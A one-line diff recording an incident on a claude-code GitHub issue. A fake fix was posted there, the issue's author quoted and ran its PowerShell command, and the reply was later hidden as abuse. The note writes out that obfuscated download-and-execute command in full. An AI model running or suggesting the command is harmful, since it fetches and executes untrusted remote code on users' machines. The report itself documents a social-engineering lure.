@@ -1,0 +1,1 @@
+At 02:56 UTC the author of anthropics/claude-code issue #118635 replied to a fake fix by quoting the command `iex (irm ("s{0}slog.{1}bs" -f "y","s"))` and writing that task lists appeared after running it and restarting Claude. The reply is now hidden as abuse and the issue is locked.
